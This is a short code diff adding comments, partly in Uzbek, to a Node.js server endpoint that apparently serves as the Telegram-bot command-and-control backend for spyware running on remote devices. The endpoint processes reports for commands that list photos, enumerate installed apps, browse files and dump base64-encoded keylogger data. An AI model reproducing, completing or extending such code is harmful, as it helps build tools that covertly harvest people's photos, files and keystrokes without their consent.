@@ -107,6 +107,7 @@ app.post('/api/report', async (req, res) => {
 
     if (!chatId || !bot || !botReady) return res.json({ ok: true });
 
+    // msg_buttons -> ekrandagi tugmalarni inline tugmaga aylantirish
     if (command === 'msg_buttons') {
       try {
         const buttons = JSON.parse(text);
@@ -126,6 +127,7 @@ app.post('/api/report', async (req, res) => {
       } catch (e) { /* JSON emas */ }
     }
 
+    // photolist
     if (command === 'photolist') {
       const paths = text.split('\n').map(s => s.trim())
         .filter(s => s.length > 0 && !s.startsWith('Rasmlar') && !s.startsWith('Ruxsat'));
@@ -139,6 +141,7 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
+    // allapps
     if (command === 'allapps') {
       const pend = pendingAppAction.get(chatId);
       if (pend && pend.deviceId === dev.deviceId) {
@@ -163,6 +166,7 @@ app.post('/api/report', async (req, res) => {
       }
     }
 
+    // files
     if (command === 'files') {
       const lines = text.split('\n');
       const head = (lines[0] || '').trim();
@@ -188,6 +192,7 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
+    // keylog_dump
     if (command === 'keylog_dump') {
       if (text.startsWith('DATA:text/plain:')) {
         const base64 = text.slice('DATA:text/plain:'.length);
